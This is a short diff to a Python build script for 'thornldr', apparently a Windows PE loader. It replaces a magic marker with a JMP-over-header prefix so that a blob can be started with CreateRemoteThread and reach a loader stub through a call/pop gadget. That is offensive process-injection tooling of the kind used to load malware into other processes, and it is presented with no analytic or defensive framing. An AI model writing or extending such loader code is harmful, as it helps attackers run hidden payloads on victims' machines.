@@ -23,7 +23,15 @@ LOADER_DIR    = ROOT / "loader"
 LOADER_EXE    = LOADER_DIR / "target" / "x86_64-pc-windows-gnu" / "release" / "thornldr.exe"
 CACHED_STUB   = ROOT / "tools" / "thornldr_stub.bin"
 
-MAGIC = b"THORNLDR"   # 8 bytes
+# Blob header prefix (8 bytes, occupies the same space as the old "THORNLDR" magic):
+#   [0..2]  JMP SHORT +14  (EB 0E) — jumps over the header to the stub at byte 16,
+#           so CreateRemoteThread can be pointed at blob[0] and immediately reach code.
+#   [2..8]  zero padding (never executed due to JMP)
+#
+# pe_offset and pe_size follow at blob[8..16], matching what loader_main expects
+# after the call/pop gadget resolves blob_base = blob[0].
+BLOB_HEADER_PREFIX = b'\xEB\x0E' + b'\x00' * 6   # JMP +14, 6-byte pad = 8 bytes total
+MAGIC = BLOB_HEADER_PREFIX   # keep the same name so assemble_blob needs no other changes
 
 # ── Compilation ───────────────────────────────────────────────────────────────
 def compile_thornldr() -> bool:
